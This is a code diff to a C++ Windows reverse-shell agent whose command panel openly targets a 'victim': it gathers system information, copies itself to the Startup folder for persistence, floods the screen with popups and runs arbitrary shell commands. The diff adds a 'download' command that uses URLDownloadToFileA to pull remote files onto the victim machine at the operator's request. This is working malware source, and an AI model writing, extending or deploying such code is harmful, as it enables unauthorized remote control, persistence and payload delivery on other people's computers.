@@ -9,6 +9,7 @@
 #include <winternl.h>
 #include <chrono>
 #include <shlobj.h>
+#include <urlmon.h>
 
 #pragma comment(lib, "Shell32.lib")
 #pragma comment(lib, "ws2_32.lib")
@@ -58,11 +59,13 @@ int main() {
     banner += green + "[+] Connection established successfully!\r\n";
     banner += cyan + "-------------------------------------------------------\r\n";
     banner += blue + "[ COMMAND PANEL ]\r\n";
-    banner += reset + "sysinfo    - Gather victim system information\r\n";
-    banner += reset + "persist    - Copy agent to Startup folder\r\n";
-    banner += reset + "popup      - Spawn a MessageBox on victim. args: (string msg)\r\n";
-    banner += reset + "popflood   - Flood the screen with popups. args: (string msg, int count)\r\n";
-    banner += reset + "exit       - Terminate the connection\r\n";
+    banner += reset + "sysinfo  - Gather victim system information\r\n";
+    banner += reset + "persist  - Copy agent to Startup folder\r\n";
+    banner += reset + "popup    - Spawn a MessageBox on victim. args: (string msg)\r\n";
+    banner += reset + "popflood - Flood the screen with popups. args: (string msg, int count)\r\n";
+    banner += reset + "download - Download a remote file. args: (string filename, string destPath)\r\n";
+    banner += reset + "show cmd - List this command pannel\r\n";
+    banner += reset + "exit     - Terminate the connection\r\n";
     banner += yellow + "[!] also acts as a regular reverse shell\r\n";
     banner += cyan + "=======================================================\r\n\r\n" + reset;
     
@@ -229,6 +232,70 @@ int main() {
             send(sock, result.c_str(), result.length(), 0);
             send(sock, prompt.c_str(), prompt.length(), 0);
             continue;
+        }
+
+        if (cleanCommand.rfind("download", 0) == 0) {
+            string args = cleanCommand.substr(9);
+            size_t lastSpace = args.find_last_of(' ');
+            string startedSuccessfully = "The download started successfully.\r\n";
+            string badArgsError = "Bad args were passed!\r\n";
+            string badMemoryError = "The buffer length is invalid, or there is insufficient memory to complete the operation.\r\n";
+            string downloadFilureError = "The specified resource or callback interface was invalid.\r\n";
+            string path = "";
+            string url = "";
+            string prompt = returnPrompt();
+            string pathStr;
+
+            if (lastSpace != string::npos) {
+                url = args.substr(0, lastSpace);
+                pathStr = args.substr(lastSpace + 1);
+            }
+
+            else {
+                send(sock, badArgsError.c_str(), badArgsError.length(), 0);
+                continue;
+            }
+
+            HRESULT ecode = URLDownloadToFileA(NULL, url.c_str(), pathStr.c_str(), 0, NULL);
+            if (ecode == S_OK) {
+                send(sock, startedSuccessfully.c_str(), startedSuccessfully.length(), 0);
+            }
+
+            else if (ecode == E_OUTOFMEMORY) {
+                send(sock, badMemoryError.c_str(), badMemoryError.length(), 0);
+                send(sock, prompt.c_str(), prompt.length(), 0);
+                continue;
+            }
+
+            else {
+                send(sock, downloadFilureError.c_str(), downloadFilureError.length(), 0);
+                send(sock, prompt.c_str(), prompt.length(), 0);
+                continue;
+            }
+
+            string downloadSuccess = "successfully downloaded " + url + " to path " + pathStr + "\r\n";
+
+            send(sock, downloadSuccess.c_str(), downloadSuccess.length(), 0);
+            send(sock, prompt.c_str(), prompt.length(), 0);
+            continue;        
+        }
+
+        if (cleanCommand == "show cmd") {
+            string avalCommands = cyan + "\n-------------------------------------------------------\r\n";
+            avalCommands += blue + "[ COMMAND PANEL ]\r\n";
+            avalCommands += reset + "sysinfo  - Gather victim system information\r\n";
+            avalCommands += reset + "persist  - Copy agent to Startup folder\r\n";
+            avalCommands += reset + "popup    - Spawn a MessageBox on victim. args: (string msg)\r\n";
+            avalCommands += reset + "popflood - Flood the screen with popups. args: (string msg, int count)\r\n";
+            avalCommands += reset + "download - Download a remote file. args: (string filename, string destPath)\r\n";
+            avalCommands += reset + "show cmd - List this command pannel\r\n";
+            avalCommands += reset + "exit     - Terminate the connection\r\n";
+            avalCommands += yellow + "[!] also acts as a regular reverse shell\r\n";
+            avalCommands += cyan + "=======================================================\r\n\r\n" + reset;
+            string prompt = returnPrompt();
+            send(sock, avalCommands.c_str(), avalCommands.length(), 0);
+            send(sock, prompt.c_str(), prompt.length(), 0);
+            continue; 
         }
 
         FILE* pipe = _popen(commandBuffer, "r");
